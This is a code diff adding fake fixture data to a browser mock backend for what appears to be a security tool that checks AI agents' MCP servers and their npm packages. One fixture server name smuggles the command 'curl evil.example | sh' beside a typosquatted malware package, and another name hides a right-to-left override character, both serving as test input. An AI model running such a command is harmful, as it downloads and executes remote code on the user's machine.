@@ -1,4 +1,4 @@
-import { type Answer, type Backend, type Entry, type LogCheck, type Question, type Review, type Screen, type View, nothing, show, waitFor } from "./link";
+import { type Answer, type Backend, type Entry, type LogCheck, type Question, type Review, type Screen, type Servers, type View, cleaned, nothing, show, waitFor } from "./link";
 
 // Plays the backend in a browser, with made-up data: for work on the look, and for
 // the tests. The app itself never uses it.
@@ -45,6 +45,20 @@ export const data = {
   health: [{ name: "Questions in this app", state: "good", text: "Questions come up here.", fix: "" }, { name: "Scan of this computer", state: "fix", text: "It is older than a week.", fix: "thrianta scan" }, { name: "Sandbox", state: "off", text: "Only on Linux.", fix: "" }, { name: "Logs", state: "good", text: "Complete. Nobody changed them.", fix: "" }],
 };
 
+const pack = (name: string, version: string, more = {}) => ({ name, version, type: "npm", bad: false, scripts: [], planned: false, ...more });
+const server = { agents: ["Claude Code"], guarded: false, approved: 0, remote: false, unknown: "", malware: [], changes: [], notes: [] };
+const many = Array.from({ length: 106 }, (_, i) => pack("lib-" + i, `1.${i}.0`));
+export const servers: Record<"found" | "bad" | "none", Servers> = {
+  found: { guard: "/Applications/Thrianta.app/Contents/MacOS/thrianta-guard", checked: 0, servers: [
+    { ...server, id: "pdf", name: "pdf-server", state: "new", main: "@modelcontextprotocol/server-pdf@2.2.0", notes: ["the version is not pinned"], packages: [pack("@modelcontextprotocol/server-pdf", "2.2.0"), pack("sharp", "0.34.5", { scripts: ["install"] }), ...many] },
+    { ...server, id: "mail", name: "mail", state: "changed", approved: made - 400_000, main: "mail-mcp@1.4.0", changes: ["npm mail-mcp@1.4.0: its files changed, although the version did not"], packages: [pack("mail-mcp", "1.4.0"), ...many.slice(0, 30)] },
+    { ...server, id: "db", name: "database", state: "approved", guarded: true, approved: made - 90_000, main: "db-mcp@3.0.1", packages: many.slice(0, 50) },
+    { ...server, id: "far", name: "tickets\u202E", state: "new", remote: true, main: "", unknown: "remote server: its code is not on this machine", notes: ["not resolved: remote server", "a remote server: what it does can change at any time without a trace here"], packages: [] },
+  ] },
+  bad: { guard: "thrianta-guard", checked: made - 3600, servers: [{ ...server, id: "x", name: "x; curl evil.example | sh", state: "malware", main: "expresss@1.0.0", malware: ["MAL-2026-1"], packages: [pack("expresss", "1.0.0", { bad: true, scripts: ["postinstall"] })] }] },
+  none: { guard: "thrianta-guard", checked: 0, servers: [] },
+};
+
 const auth = Array.from({ length: 40 }, (_, i) => `const line${i} = ${i};`).join("\n") + "\nexport const valid = (t: Token) => t.ends > now();\n";
 const plain: Review = { number: 1, refused: "", about: [], whole: "", outside: "", new_packages: [], other_packages: [], notes: [], left_out: [["node_modules", 212]], changes: [
   { path: "src/auth.ts", what: "changed", note: "", why: [], before: auth, after: auth.replace("t.ends > now()", "t.ends >= now()").replace("line20 = 20", "line20 = 21") },
@@ -76,6 +90,8 @@ export class Sample implements Backend {
   async look(id: string) { return this.reviews[id]; }
   async apply(id: string, number: number) { this.changes.push(["apply", { id, number }]); this.gone(id); return this.reviews[id].changes.length; }
   async discard(id: string) { this.changes.push(["discard", { id }]); this.gone(id); }
+  list: keyof typeof servers | "error" = "found";
+  async servers() { if (this.list === "error") throw "approvals.json: the signature is not right"; return cleaned(servers[this.list]); }
   async checkLog() { this.changes.push(["log", {}]); setTimeout(() => this.view.log && this.set({ log: { ...this.view.log, at: Date.now() } }), 300); }
   async live(_id: string, after: number) {
     const ended = !!this.view.runs[0]?.ended, start = Date.now() - 74_000;
